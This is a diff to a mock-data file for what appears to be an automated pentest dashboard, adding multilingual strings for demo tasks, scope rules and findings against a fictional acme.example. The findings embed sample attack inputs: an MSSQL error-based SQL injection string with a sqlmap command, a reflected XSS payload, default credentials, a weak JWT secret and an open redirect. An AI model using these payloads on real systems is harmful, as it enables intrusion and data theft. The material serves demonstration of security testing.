@@ -3,6 +3,24 @@
 // self-consistent (one company "Acme", a few tasks, findings, exploration graph,
 // sessions/activity, traffic, agents, etc.) so every page looks populated.
 
+
+// ── mock 数据按界面语言出（README/演示截图口径）──────────────────────────────
+// locale 来源 = pojun_locale cookie（boot 脚本在应用脚本前已写入）。
+type Locale5 = readonly [zh: string, en: string, ru: string, ja: string, ko: string];
+function mockLocale(): string {
+  if (typeof document === "undefined") return "zh-CN";
+  const m = document.cookie.match(/(?:^|; )pojun_locale=([^;]*)/);
+  return m ? decodeURIComponent(m[1]) : "zh-CN";
+}
+function L(...v: Locale5): string {
+  const loc = mockLocale();
+  if (loc === "en") return v[1];
+  if (loc === "ru") return v[2];
+  if (loc === "ja") return v[3];
+  if (loc === "ko") return v[4];
+  return v[0];
+}
+
 import type {
   Activity,
   Agent,
@@ -70,9 +88,9 @@ export const tasks: Task[] = [
   {
     id: "t-acme-web",
     category_id: 1,
-    category_name: "外部评估",
-    description: "Acme 官网与后台外部渗透（acme.example）",
-    goal: "拿到 acme.example 后台管理权限，确认可读取用户敏感数据。",
+    category_name: L("外部评估","External assessment","Внешняя оценка","外部評価","외부 평가"),
+    description: L("Acme 官网与后台外部渗透（acme.example）","Acme web & admin external pentest (acme.example)","Внешний пентест сайта и админки Acme (acme.example)","Acme ウェブ&管理画面外部ペネトレーション（acme.example）","Acme 웹·관리자 외부 침투 테스트(acme.example)"),
+    goal: L("拿到 acme.example 后台管理权限，确认可读取用户敏感数据。","Obtain admin access on acme.example and confirm ability to read user-sensitive data.","Получить доступ к админке acme.example и подтвердить чтение чувствительных данных пользователей.","acme.example の管理権限を取得し、ユーザー機微データの読み取り可否を確認する。","acme.example 관리자 권한을 획득하고 사용자 민감 데이터 읽기 가능 여부를 확인한다."),
     status: "running",
     created_at: T("2026-07-24T09:12:00Z"),
     created_unix: 1785489120,
@@ -96,9 +114,9 @@ export const tasks: Task[] = [
   {
     id: "t-acme-api",
     category_id: 2,
-    category_name: "API 专项",
-    description: "api.acme.example 越权与注入测试",
-    goal: "评估 api.acme.example 订单/用户接口的越权(IDOR)与注入风险。",
+    category_name: L("API 专项","API focus","API-специализация","API 特化","API 전문"),
+    description: L("api.acme.example 越权与注入测试","api.acme.example IDOR & injection testing","Тесты IDOR и инъекций api.acme.example","api.acme.example 越権（IDOR）とインジェクション検査","api.acme.example IDOR·인젝션 테스트"),
+    goal: L("评估 api.acme.example 订单/用户接口的越权(IDOR)与注入风险。","Assess IDOR and injection risks in api.acme.example order/user endpoints.","Оценить риски IDOR и инъекций в эндпоинтах заказов и пользователей api.acme.example.","api.acme.example の注文・ユーザーAPIのIDOR・インジェクションリスクを評価する。","api.acme.example 주문·사용자 API의 IDOR·인젝션 위험을 평가한다."),
     status: "running",
     created_at: T("2026-07-25T14:05:00Z"),
     created_unix: 1785592500,
@@ -122,9 +140,9 @@ export const tasks: Task[] = [
   {
     id: "t-shop-pay",
     category_id: 2,
-    category_name: "API 专项",
-    description: "shop.acme.example 支付与订单链路",
-    goal: "评估支付与订单接口的越权、金额篡改与竞态风险。",
+    category_name: L("API 专项","API focus","API-специализация","API 特化","API 전문"),
+    description: L("shop.acme.example 支付与订单链路","shop.acme.example payment & order flow","Платёжный и заказной контур shop.acme.example","shop.acme.example 決済・注文フロー","shop.acme.example 결제·주문 플로우"),
+    goal: L("评估支付与订单接口的越权、金额篡改与竞态风险。","Assess IDOR, amount tampering and race-condition risks in payment/order APIs.","Оценить IDOR, подмену сумм и race-condition в платёжных API.","決済・注文APIの越権・金額改竄・競合状態リスクを評価する。","결제·주문 API의 IDOR·금액 변조·경쟁 상태 위험을 평가한다."),
     status: "paused",
     created_at: T("2026-07-22T08:30:00Z"),
     created_unix: 1785313800,
@@ -147,9 +165,9 @@ export const tasks: Task[] = [
   {
     id: "t-vpn-edge",
     category_id: 1,
-    category_name: "外部评估",
-    description: "对外暴露面侦察（VPN / 边界服务）",
-    goal: "识别 acme.example 对外暴露的可利用边界服务。",
+    category_name: L("外部评估","External assessment","Внешняя оценка","外部評価","외부 평가"),
+    description: L("对外暴露面侦察（VPN / 边界服务）","External exposure recon (VPN / edge services)","Разведка внешней поверхности (VPN и граничные сервисы)","外部露出面の偵察（VPN・エッジサービス）","외부 노출면 정찰(VPN·경계 서비스)"),
+    goal: L("识别 acme.example 对外暴露的可利用边界服务。","Identify exploitable edge services exposed by acme.example.","Выявить эксплуатируемые граничные сервисы acme.example.","acme.example の公開境界サービスの悪用可能性を特定する。","acme.example의 공개 경계 서비스 악용 가능성을 식별한다."),
     status: "done",
     created_at: T("2026-07-18T08:00:00Z"),
     created_unix: 1784966400,
@@ -184,14 +202,14 @@ for (const task of tasks) {
 export const taskCategories: TaskCategory[] = [
   {
     id: 1,
-    name: "外部评估",
+    name: L("外部评估","External assessment","Внешняя оценка","外部評価","외부 평가"),
     task_count: 2,
     created_at: T("2026-07-18T08:00:00Z"),
     updated_at: T("2026-07-25T08:00:00Z"),
   },
   {
     id: 2,
-    name: "API 专项",
+    name: L("API 专项","API focus","API-специализация","API 特化","API 전문"),
     task_count: 2,
     created_at: T("2026-07-19T08:00:00Z"),
     updated_at: T("2026-07-24T08:00:00Z"),
@@ -201,17 +219,17 @@ export const taskCategories: TaskCategory[] = [
 export const taskTemplates: TaskTemplate[] = [
   {
     id: 1,
-    name: "外部 Web 渗透",
-    description: "对目标互联网暴露面开展黑盒渗透测试，覆盖站点、接口和常见管理入口。",
-    goal: "识别并验证可造成未授权访问、敏感数据泄露或服务器失陷的安全问题。",
+    name: L("外部 Web 渗透","External web pentest","Внешний веб-пентест","外部 Web ペネトレ","외부 웹 침투"),
+    description: L("对目标互联网暴露面开展黑盒渗透测试，覆盖站点、接口和常见管理入口。","Black-box pentest of the target's internet-facing surface: sites, APIs and common admin entries.","Чёрный ящик по интернет-поверхности цели: сайты, API и типовые админ-входы.","対象のインターネット露出面へのブラックボックステスト。サイト・API・一般的な管理入口を Coverage。","대상 인터넷 노출면 블랙박스 침투 테스트. 사이트·API·일반 관리 입구 커버."),
+    goal: L("识别并验证可造成未授权访问、敏感数据泄露或服务器失陷的安全问题。","Identify and verify security issues enabling unauthorized access, sensitive-data disclosure or server compromise.","Выявить и подтвердить проблемы, ведущие к несанкционированному доступу, утечке данных или компрометации сервера.","未認可アクセス・機微データ漏洩・サーバー乗っ取りにつながる問題を特定・検証。","무단 접근·민감 데이터 유출·서버 장악으로 이어지는 보안 문제 식별·검증."),
     created_at: T("2026-07-20T08:00:00Z"),
     updated_at: T("2026-07-25T08:00:00Z"),
   },
   {
     id: 2,
-    name: "API 越权专项",
-    description: "围绕目标 API 的身份认证、对象级授权和角色边界开展专项测试。",
-    goal: "确认是否存在 IDOR、水平越权、垂直越权及批量数据访问风险。",
+    name: L("API 越权专项","API authorization deep-dive","Специализация по API-авторизации","API 越権特化","API 권한 전문"),
+    description: L("围绕目标 API 的身份认证、对象级授权和角色边界开展专项测试。","Focused testing of the target API's authentication, object-level authorization and role boundaries.","Целенаправленные тесты аутентификации API, объектной авторизации и границ ролей.","対象 API の認証・オブジェクトレベル認可・ロール境界の特化テスト。","대상 API의 인증·오브젝트 수준 권한·역할 경계 전문 테스트."),
+    goal: L("确认是否存在 IDOR、水平越权、垂直越权及批量数据访问风险。","Confirm IDOR, horizontal/vertical authorization flaws and bulk data access risks.","Подтвердить IDOR, горизонтальные/вертикальные ошибки авторизации и риски массового доступа.","IDOR・水平越権・垂直越権・大量データアクセスリスクの有無を確認。","IDOR·수평/수직 권한 결함·대량 데이터 접근 위험 확인."),
     created_at: T("2026-07-19T08:00:00Z"),
     updated_at: T("2026-07-24T08:00:00Z"),
   },
@@ -224,7 +242,7 @@ export const taskGoalsByTask: Record<string, TaskGoal[]> = {
   "t-acme-web": [
     {
       id: "g1",
-      text: "获取 acme.example 后台管理权限，并能访问用户管理页",
+      text: L("获取 acme.example 后台管理权限，并能访问用户管理页","Obtain admin access on acme.example including the user management page","Доступ к админке acme.example, включая страницу управления пользователями","acme.example の管理権限とユーザー管理画面へのアクセス","acme.example 관리자 권한 및 사용자 관리 페이지 접근"),
       vulnclass: "Weak Credentials",
       state: "met",
       origin: "goals",
@@ -232,7 +250,7 @@ export const taskGoalsByTask: Record<string, TaskGoal[]> = {
     },
     {
       id: "g3",
-      text: "从外网突破 DMZ，建立可复用的内网立足点",
+      text: L("从外网突破 DMZ，建立可复用的内网立足点","Break through the DMZ and establish a reusable internal foothold","Пробить DMZ и создать многоразовый внутренний плацдарм","DMZ を突破し再利用可能な足がかりを築く","DMZ 돌파 후 재사용 가능한 내부 거점 확보"),
       vulnclass: "Remote Code Execution",
       state: "met",
       origin: "goals",
@@ -240,7 +258,7 @@ export const taskGoalsByTask: Record<string, TaskGoal[]> = {
     },
     {
       id: "g4",
-      text: "内网横向至 DC01，证明可获得域管理员权限",
+      text: L("内网横向至 DC01，证明可获得域管理员权限","Move laterally to DC01 and prove Domain Admin is obtainable","Смещение к DC01 и доказательство получения Domain Admin","DC01 へ横展し Domain Admin 取得を証明","DC01로 횡이동해 Domain Admin 획득 입증"),
       vulnclass: "Domain Compromise",
       state: "met",
       origin: "goals",
@@ -248,7 +266,7 @@ export const taskGoalsByTask: Record<string, TaskGoal[]> = {
     },
     {
       id: "g2",
-      text: "读取 3 名非当前账号用户的订单敏感字段作为影响证明",
+      text: L("读取 3 名非当前账号用户的订单敏感字段作为影响证明","Read order-sensitive fields of 3 other users as impact proof","Прочесть чувствительные поля заказов 3 чужих пользователей как доказательство","他ユーザー3名の注文機微フィールドを影響証明として読む","타 사용자 3명의 주문 민감 필드를 영향 증명으로 읽기"),
       vulnclass: "IDOR",
       state: "open",
       origin: "goals",
@@ -256,7 +274,7 @@ export const taskGoalsByTask: Record<string, TaskGoal[]> = {
     },
     {
       id: "g5",
-      text: "完成影响面分级与修复建议，生成可交付报告",
+      text: L("完成影响面分级与修复建议，生成可交付报告","Grade the impact, write remediation advice and produce the deliverable report","Оценить воздействие, дать рекомендации и собрать отчёт","影響度の grading と修正提案を行い成果物レポートを生成","영향 등급·수정 권고를 마무리하고 납품 보고서 생성"),
       state: "open",
       origin: "goals",
       ts: T("2026-07-26T03:45:00Z"),
@@ -269,35 +287,35 @@ export const taskConstraintsByTask: Record<string, TaskConstraint[]> = {
     {
       id: "c1",
       kind: "allow",
-      text: "仅测试 acme.example、api.acme.example、admin.acme.example 及其子域",
+      text: L("仅测试 acme.example、api.acme.example、admin.acme.example 及其子域","Only test acme.example, api.acme.example, admin.acme.example and their subdomains","Тестировать только acme.example и её поддомены","acme.example とそのサブドメのみテスト対象","acme.example·api·admin 및 하위 도메인만 테스트"),
       origin: "operator",
       ts: T("2026-07-24T09:14:00Z"),
     },
     {
       id: "c2",
       kind: "deny",
-      text: "禁止向 pay.acme.example 发送任何请求（支付生产域）",
+      text: L("禁止向 pay.acme.example 发送任何请求（支付生产域）","No requests to pay.acme.example (production payment domain)","Никаких запросов к pay.acme.example (прод-домен оплат)","pay.acme.example への送信禁止（決済本番ドメイン）","pay.acme.example 요청 금지(결제 운영 도메인)"),
       origin: "operator",
       ts: T("2026-07-24T09:14:00Z"),
     },
     {
       id: "c3",
       kind: "deny",
-      text: "登录面口令尝试不超过 5 组，禁止大字典爆破",
+      text: L("登录面口令尝试不超过 5 组，禁止大字典爆破","At most 5 credential attempts on login forms; no dictionary brute-force","Не более 5 попыток пароля на форме входа; без словарного брутфорса","ログイン試行は5組まで。大型辞書攻撃は禁止","로그인 시도 5세트 이하, 대형 사전 무차별 금지"),
       origin: "operator",
       ts: T("2026-07-24T09:15:00Z"),
     },
     {
       id: "c4",
       kind: "deny",
-      text: "上传仅验证能力边界，不落地 webshell、不写持久化后门",
+      text: L("上传仅验证能力边界，不落地 webshell、不写持久化后门","Uploads only prove the capability boundary: no webshell, no persistence backdoor","Загрузка — только проверка границы возможностей: без webshell и бэкдоров","アップロードは能力境界の検証のみ。WebShell 設置・永続バックドラー禁止","업로드는 능력 경계 검증만. 웹셸 설치·영속 백도어 금지"),
       origin: "operator",
       ts: T("2026-07-24T09:15:00Z"),
     },
     {
       id: "c5",
       kind: "allow",
-      text: "允许用两个自有测试账号做水平越权对照",
+      text: L("允许用两个自有测试账号做水平越权对照","Two own test accounts may be used for horizontal authorization comparison","Разрешены две собственные тестовые УЗ для сравнения горизонтальной авторизации","自前テストアカウント2つで水平越権の比較を許可","보유 테스트 계정 2개로 수평 권한 비교 허용"),
       origin: "operator",
       ts: T("2026-07-25T10:20:00Z"),
     },
@@ -346,13 +364,13 @@ export const taskEgressByTask: Record<string, TaskEgressResponse> = {
       schema_version: 1,
       source: "task_agent_bundle",
       captured_at: mockCapturedAt,
-      build_version: "v0.4.135",
+      build_version: "v0.4.138",
       capture: {
         enabled: true,
         injected: true,
         effective: true,
         ca_present: true,
-        note: "记录代理正在监听；HTTPS 通过平台 CA 解密后逐请求留痕。",
+        note: L("记录代理正在监听；HTTPS 通过平台 CA 解密后逐请求留痕。","The recording proxy is listening; HTTPS is decrypted via the platform CA and logged request-by-request.","Записывающий прокси слушает; HTTPS расшифровывается через CA платформы и пишется по-запросно.","記録プロキシが待受中。HTTPS はプラットフォーム CA で復号しリクエスト単位で記録。","기록 프록시가 수신 중. HTTPS는 플랫폼 CA로 복호화해 요청 단위 기록."),
       },
       strict_egress: false,
       pool: { configured: true, available: 3, strategy: "round_robin" },
@@ -364,7 +382,7 @@ export const taskEgressByTask: Record<string, TaskEgressResponse> = {
         address: "http://egress-gw.acme-lab.test:3128",
         has_auth: false,
         parse_ok: true,
-        note: "记录代理的上游策略；不表示真实公网出口 IP。",
+        note: L("记录代理的上游策略；不表示真实公网出口 IP。","The recording proxy's upstream policy; it does not represent the real public egress IP.","Стратегия upstream записывающего прокси; не представляет реальный публичный IP выхода.","記録プロキシの上流ポリシー。実際の公網出口 IP を表すものではありません。","기록 프록시의 업스트림 정책. 실제 공개 출구 IP를 나타내지 않습니다."),
       },
       egress: mockWorkerEgress,
       roles: [
@@ -375,7 +393,7 @@ export const taskEgressByTask: Record<string, TaskEgressResponse> = {
       roles_uniform: true,
       observed: {
         known: false,
-        reason: "构建期只记录声明与注入结果，不探测真实公网出口 IP。",
+        reason: L("构建期只记录声明与注入结果，不探测真实公网出口 IP。","At build time only declarations and injected results are recorded; the real public egress IP is not probed.","При сборке записываются только декларации и результат инъекции; реальный публичный IP не проверяется.","構築時に記録するのは宣言と注入結果のみ。実際の公網出口 IP は探査しません。","빌드 시 선언과 주입 결과만 기록. 실제 공개 출구 IP는 탐지하지 않습니다."),
       },
       platform_surfaces: {
         surfaces: [
@@ -383,21 +401,21 @@ export const taskEgressByTask: Record<string, TaskEgressResponse> = {
             id: "bash",
             scope: "shell",
             egress: "live_proxy_addr",
-            note: "Bash 子进程继承 HTTP(S)_PROXY；每次调用按当前设置实时解析。",
+            note: L("Bash 子进程继承 HTTP(S)_PROXY；每次调用按当前设置实时解析。","Bash subprocesses inherit HTTP(S)_PROXY; each call resolves against the current settings in real time.","Дочерние процессы Bash наследуют HTTP(S)_PROXY; каждый вызов разрешается по текущим настройкам.","Bash 子プロセスは HTTP(S)_PROXY を継承。呼び出しごとに現在の設定で解決。","Bash 하위 프로세스는 HTTP(S)_PROXY 상속. 호출마다 현재 설정으로 실시간 해석."),
           },
           {
             id: "mcp:playwright",
             scope: "external",
             egress: "live_proxy_addr",
-            note: "MCP server 由 SDK 启动，出口由进程环境与 server 自身配置决定。",
+            note: L("MCP server 由 SDK 启动，出口由进程环境与 server 自身配置决定。","MCP servers are started by the SDK; egress is decided by the process environment and the server's own config.","MCP-серверы запускает SDK; канал определяется окружением процесса и конфигом сервера.","MCP サーバーは SDK が起動。出口はプロセス環境とサーバー自身の設定で決まります。","MCP 서버는 SDK가 기동. 출구는 프로세스 환경과 서버 자체 설정이 결정."),
           },
         ],
-        note: "旁路执行面没有统一的请求入口，回执只声明解析方式，不保证实际出口。",
+        note: L("旁路执行面没有统一的请求入口，回执只声明解析方式，不保证实际出口。","Bypass execution surfaces have no unified request entry; the receipt only declares how egress is resolved, without guaranteeing the actual exit.","У обходных поверхностей нет единого входа запросов; квитанция лишь декларирует способ разрешения, не гарантируя фактический выход.","バイパス実行面に統一されたリクエスト入口はなく、受領書は解決方式の宣言のみで実際の出口を保証しません。","우회 실행면에는 통합 요청 입구가 없어 영수증은 해석 방식만 선언하며 실제 출구를 보장하지 않습니다."),
       },
       ua: {
         task_level_override: "none",
         observation: "declaration_only",
-        note: "UA 为构建时声明；工具自带 UA 与浏览器真实 UA 可能不同。",
+        note: L("UA 为构建时声明；工具自带 UA 与浏览器真实 UA 可能不同。","UA is declared at build time; tool-native UAs and the browser's real UA may differ.","UA декларируется при сборке; UA инструментов и реальный UA браузера могут отличаться.","UA は構築時の宣言。ツール固有 UA とブラウザの実 UA は異なる場合があります。","UA는 빌드 시 선언. 도구 고유 UA와 브라우저 실제 UA는 다를 수 있습니다."),
         surfaces: [
           {
             id: "http_request",
@@ -405,20 +423,20 @@ export const taskEgressByTask: Record<string, TaskEgressResponse> = {
             class: "platform_fixed",
             value:
               "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-            note: "原生 HTTP 执行器默认 UA，可按任务覆盖。",
+            note: L("原生 HTTP 执行器默认 UA，可按任务覆盖。","Default UA of the native HTTP executor; overridable per task.","UA по умолчанию нативного HTTP-исполнителя; переопределяется на задачу.","ネイティブ HTTP 実行器の既定 UA。タスク単位で上書き可能。","네이티브 HTTP 실행기 기본 UA. 작업 단위로 재정의 가능."),
           },
           {
             id: "bash",
             scope: "shell",
             class: "runtime_default",
-            note: "curl / wget 等使用工具自身默认 UA。",
+            note: L("curl / wget 等使用工具自身默认 UA。","curl / wget etc. use the tools' own default UA.","curl / wget и т.п. используют собственный UA инструментов.","curl / wget などはツール固有の既定 UA を使用。","curl / wget 등은 도구 자체 기본 UA 사용."),
           },
           {
             id: "mcp:playwright",
             scope: "external",
             class: "tool_own",
             value: "Playwright/1.52 (Chromium 131)",
-            note: "浏览器真实 UA 由 Playwright 与 browser context 决定。",
+            note: L("浏览器真实 UA 由 Playwright 与 browser context 决定。","The browser's real UA is decided by Playwright and the browser context.","Реальный UA браузера определяется Playwright и контекстом браузера.","ブラウザの実 UA は Playwright と browser context が決定。","브라우저 실제 UA는 Playwright와 browser context가 결정."),
           },
         ],
       },
@@ -513,7 +531,7 @@ export const companies: Company[] = [
     logo: "",
     asset_count: 18,
     scope: [
-      { id: 1, company_id: 1, kind: "domain", domain: "acme.example", raw: "acme.example", reason: "主域" },
+      { id: 1, company_id: 1, kind: "domain", domain: "acme.example", raw: "acme.example", reason: L("主域","Primary domain","Основной домен","メインドメイン","주 도메인") },
       { id: 2, company_id: 1, kind: "cidr", net: "203.0.113.0/24", raw: "203.0.113.0/24" },
       { id: 3, company_id: 1, kind: "ip", net: "198.51.100.20", raw: "198.51.100.20" },
     ],
@@ -653,11 +671,11 @@ export const assets: Asset[] = [
     company_id: 1,
     task_ids: [1],
     url: "https://www.acme.example",
-    app_name: "Acme 官网",
+    app_name: L("Acme 官网","Acme corporate site","Сайт Acme","Acme 公式サイト","Acme 공식 사이트"),
     category: "corp",
     status_code: 200,
     content_length: 48213,
-    page_title: "Acme Corp — 企业官网",
+    page_title: L("Acme Corp — 企业官网","Acme Corp — corporate site","Acme Corp — корпоративный сайт","Acme Corp — 企業サイト","Acme Corp - 기업 사이트"),
     technologies: ["Nginx", "React", "Cloudflare"],
     favicon_mmh3: "-1580860059",
     last_seen: T("2026-07-26T02:08:00Z"),
@@ -668,11 +686,11 @@ export const assets: Asset[] = [
     company_id: 1,
     task_ids: [1],
     url: "https://admin.acme.example",
-    app_name: "后台管理",
+    app_name: L("后台管理","Admin panel","Админ-панель","管理画面","관리자"),
     category: "admin",
     status_code: 200,
     content_length: 12044,
-    page_title: "Acme Admin 登录",
+    page_title: L("Acme Admin 登录","Acme Admin Sign-in","Вход Acme Admin","Acme Admin ログイン","Acme Admin 로그인"),
     technologies: ["Nginx", "Vue", "Element-UI"],
     last_seen: T("2026-07-26T02:09:00Z"),
   },
@@ -812,7 +830,7 @@ export const assets: Asset[] = [
     company_id: 1,
     task_ids: [1],
     url: "http://10.10.10.20:8080",
-    app_name: "Jenkins (内部)",
+    app_name: L("Jenkins (内部)","Jenkins (internal)","Jenkins (внутренний)","Jenkins（内部）","Jenkins(내부)"),
     category: "ci",
     status_code: 200,
     content_length: 14200,
@@ -856,16 +874,16 @@ export const findings: Finding[] = [
     id: "f-1",
     assets: [assetRef(18)],
     vulnclass: "SQL Injection",
-    name: "官网搜索接口报错型 SQL 注入",
+    name: L("官网搜索接口报错型 SQL 注入","Error-based SQL injection in site search API","SQL-инъекция (error-based) в поисковом API сайта","サイト検索APIのエラーベースSQLインジェクション","사이트 검색 API 오류 기반 SQL 인젝션"),
     severity: "high",
     status: "pending",
     report:
       '## 漏洞概述\n\n`www.acme.example/search` 的 `q` 参数存在**报错型 SQL 注入**（MSSQL），可读取数据库版本、库结构乃至敏感数据。\n\n## 影响\n\n- 可读取 `acme_prod` 库的表结构与用户/订单数据\n- 报错回显便于快速构造利用，风险高\n\n## 复现步骤\n\n1. 触发报错注入：\n\n```\nGET /search?q=1\' AND 1=CONVERT(int,@@version)--\n```\n\n2. 响应回显 MSSQL 版本报错，确认可注入\n3. 进一步枚举库：`sqlmap -u "https://www.acme.example/search?q=1" --dbs`\n\n## 修复建议\n\n- 全部改用参数化查询/预编译语句，杜绝字符串拼接\n- 关闭生产环境详细报错回显\n- 数据库账号最小权限，禁用 `xp_cmdshell` 等危险扩展\n',
-    summary: "www.acme.example/search q 参数存在报错型 SQL 注入",
-    evidence: "GET /search?q=1' AND 1=CONVERT(int,@@version)-- → 返回 MSSQL 版本报错，可读库结构。",
+    summary: L("www.acme.example/search q 参数存在报错型 SQL 注入","www.acme.example/search q parameter is error-based SQL injectable","Параметр q на www.acme.example/search уязвим к error-based SQLi","www.acme.example/search の q パラメータにエラーベースSQLインジェクション","www.acme.example/search q 파라미터에 오류 기반 SQL 인젝션"),
+    evidence: L("GET /search?q=1' AND 1=CONVERT(int,@@version)-- → 返回 MSSQL 版本报错，可读库结构。","GET /search?q=1' AND 1=CONVERT(int,@@version)-- → returns the MSSQL version error; schema readable.","GET /search?q=1' AND 1=CONVERT(int,@@version)-- → возвращает ошибку версии MSSQL; схема читается.","GET /search?q=1' AND 1=CONVERT(int,@@version)-- → MSSQL バージョンのエラーを返し、スキーマが読み取れる。","GET /search?q=1' AND 1=CONVERT(int,@@version)-- → MSSQL 버전 오류 반환, 스키마 읽기 가능."),
     intent_id: "i-2",
     task_id: "t-acme-web",
-    task_description: "Acme 官网与后台外部渗透",
+    task_description: L("Acme 官网与后台外部渗透","Acme web & admin external pentest","Внешний пентест сайта и админки Acme","Acme ウェブ・管理画面外部ペネトレ","Acme 웹·관리자 외부 침투"),
     ts: T("2026-07-26T01:20:00Z"),
   },
   {
@@ -874,11 +892,11 @@ export const findings: Finding[] = [
     vulnclass: "IDOR",
     severity: "high",
     status: "pending",
-    summary: "api.acme.example/v1/orders?id= 可越权读取他人订单",
-    evidence: "将 id=1001 改为 id=1002 返回他人订单（含收货地址、手机号），无归属校验。",
+    summary: L("api.acme.example/v1/orders?id= 可越权读取他人订单","api.acme.example/v1/orders?id= allows reading other users' orders (IDOR)","api.acme.example/v1/orders?id= позволяет читать чужие заказы (IDOR)","api.acme.example/v1/orders?id= で他ユーザーの注文を閲覧可能（IDOR）","api.acme.example/v1/orders?id=로 타인 주문 열람 가능(IDOR)"),
+    evidence: L("将 id=1001 改为 id=1002 返回他人订单（含收货地址、手机号），无归属校验。","Changing id=1001 to id=1002 returns another user's order (address, phone) — no ownership check.","Замена id=1001 на id=1002 возвращает чужой заказ (адрес, телефон) — без проверки владельца.","id=1001 を id=1002 に変えると他人の注文（住所・電話番号）が返る。所有者検証なし。","id=1001을 id=1002로 바꾸면 타인 주문 반환(주소·전화번호). 소유자 검증 없음."),
     intent_id: "i-5",
     task_id: "t-acme-api",
-    task_description: "api.acme.example 越权与注入测试",
+    task_description: L("api.acme.example 越权与注入测试","api.acme.example IDOR & injection testing","Тесты IDOR и инъекций api.acme.example","api.acme.example 越権（IDOR）とインジェクション検査","api.acme.example IDOR·인젝션 테스트"),
     ts: T("2026-07-26T02:44:00Z"),
   },
   {
@@ -887,10 +905,10 @@ export const findings: Finding[] = [
     vulnclass: "Weak JWT",
     severity: "high",
     status: "pending",
-    summary: "API JWT 使用弱密钥、可离线爆破伪造",
-    evidence: "HS256，密钥 'secret'，john 5 秒破解 → 可伪造任意 sub 越权。",
+    summary: L("API JWT 使用弱密钥、可离线爆破伪造","API JWT uses a weak secret - offline brute-force and forgery possible","API JWT использует слабый секрет - возможен офлайн-подбор и подделка","API JWTの秘密鍵が弱く、オフライン解析で偽造可能","API JWT가 약한 시크릿 사용 - 오프라인 위조 가능"),
+    evidence: L("HS256，密钥 'secret'，john 5 秒破解 → 可伪造任意 sub 越权。","HS256 with secret 'secret' — john cracks it in 5 seconds; any sub can be forged for authorization bypass.","HS256 с ключом 'secret' — john взламывает за 5 секунд; можно подделать любой sub.","HS256、鍵 'secret'。john で 5 秒解読 → 任意の sub を偽造し越権可能。","HS256, 키 'secret', john 5초 크랙 → 임의 sub 위조로 권한 우회 가능."),
     task_id: "t-acme-api",
-    task_description: "api.acme.example 越权与注入测试",
+    task_description: L("api.acme.example 越权与注入测试","api.acme.example IDOR & injection testing","Тесты IDOR и инъекций api.acme.example","api.acme.example 越権（IDOR）とインジェクション検査","api.acme.example IDOR·인젝션 테스트"),
     ts: T("2026-07-26T03:02:00Z"),
   },
   {
@@ -899,10 +917,10 @@ export const findings: Finding[] = [
     vulnclass: "Reflected XSS",
     severity: "medium",
     status: "pending",
-    summary: "搜索页对 q 参数未转义，反射型 XSS",
-    evidence: "q=<script>alert(document.domain)</script> 原样回显于结果标题。",
+    summary: L("搜索页对 q 参数未转义，反射型 XSS","Search page reflects q unescaped - reflected XSS","Поисковая страница не экранирует q - reflected XSS","検索ページが q を未エスケープで反映（反射型XSS）","검색 페이지가 q를 미이스케이프 반영 - 반사형 XSS"),
+    evidence: L("q=<script>alert(document.domain)</script> 原样回显于结果标题。","q=<script>alert(document.domain)</script> is reflected verbatim in the result title.","q=<script>alert(document.domain)</script> отражается как есть в заголовке результатов.","q=<script>alert(document.domain)</script> が結果タイトルにそのまま反映。","q=<script>alert(document.domain)</script>가 결과 제목에 그대로 반영."),
     task_id: "t-acme-web",
-    task_description: "Acme 官网与后台外部渗透",
+    task_description: L("Acme 官网与后台外部渗透","Acme web & admin external pentest","Внешний пентест сайта и админки Acme","Acme ウェブ・管理画面外部ペネトレ","Acme 웹·관리자 외부 침투"),
     ts: T("2026-07-25T22:10:00Z"),
   },
   {
@@ -911,10 +929,10 @@ export const findings: Finding[] = [
     vulnclass: "Exposed .git",
     severity: "medium",
     status: "pending",
-    summary: "www.acme.example 暴露 .git 目录，可还原源码",
-    evidence: "GET /.git/HEAD → 200；git-dumper 还原出后端源码与数据库连接串注释。",
+    summary: L("www.acme.example 暴露 .git 目录，可还原源码","www.acme.example exposes a .git directory - source recoverable","www.acme.example отдаёт каталог .git - исходники восстанавливаются","www.acme.example が .git を公開（ソース復元可能）","www.acme.example이 .git 노출 - 소스 복원 가능"),
+    evidence: L("GET /.git/HEAD → 200；git-dumper 还原出后端源码与数据库连接串注释。","GET /.git/HEAD → 200; git-dumper recovers backend source and a database connection-string comment.","GET /.git/HEAD → 200; git-dumper восстанавливает исходники и комментарий со строкой подключения к БД.","GET /.git/HEAD → 200。git-dumper でバックエンドソースと DB 接続文字列のコメントを復元。","GET /.git/HEAD → 200; git-dumper로 백엔드 소스·DB 연결 문자열 주석 복원."),
     task_id: "t-acme-web",
-    task_description: "Acme 官网与后台外部渗透",
+    task_description: L("Acme 官网与后台外部渗透","Acme web & admin external pentest","Внешний пентест сайта и админки Acme","Acme ウェブ・管理画面外部ペネトレ","Acme 웹·관리자 외부 침투"),
     ts: T("2026-07-25T20:30:00Z"),
   },
   {
@@ -923,11 +941,11 @@ export const findings: Finding[] = [
     vulnclass: "Default Credentials",
     severity: "high",
     status: "pending",
-    summary: "admin.acme.example 后台默认口令 admin/admin123",
-    evidence: "登录成功，进入管理后台，可管理用户与订单。",
+    summary: L("admin.acme.example 后台默认口令 admin/admin123","admin.acme.example admin panel uses default credentials admin/admin123","Админка admin.acme.example использует дефолтные admin/admin123","admin.acme.example 管理画面が既定パス admin/admin123 のまま","admin.acme.example 관리자 기본 계정 admin/admin123"),
+    evidence: L("登录成功，进入管理后台，可管理用户与订单。","Sign-in succeeds — the admin panel opens with user and order management.","Вход успешен — открывается админка с управлением пользователями и заказами.","ログイン成功。管理画面に入り、ユーザーと注文を管理できる。","로그인 성공, 관리자 진입. 사용자·주문 관리 가능."),
     intent_id: "i-3",
     task_id: "t-acme-web",
-    task_description: "Acme 官网与后台外部渗透",
+    task_description: L("Acme 官网与后台外部渗透","Acme web & admin external pentest","Внешний пентест сайта и админки Acme","Acme ウェブ・管理画面外部ペネトレ","Acme 웹·관리자 외부 침투"),
     ts: T("2026-07-26T03:50:00Z"),
   },
   {
@@ -936,10 +954,10 @@ export const findings: Finding[] = [
     vulnclass: "Open Redirect",
     severity: "low",
     status: "pending",
-    summary: "登录后 next 参数任意跳转",
-    evidence: "/login?next=https://evil.example 登录后 302 跳到外站。",
+    summary: L("登录后 next 参数任意跳转","Unvalidated next redirect parameter after login","Невалидированный параметр редиректа next после логина","ログイン後の next パラメータで任意リダイレクト","로그인 후 next 파라미터 임의 리다이렉트"),
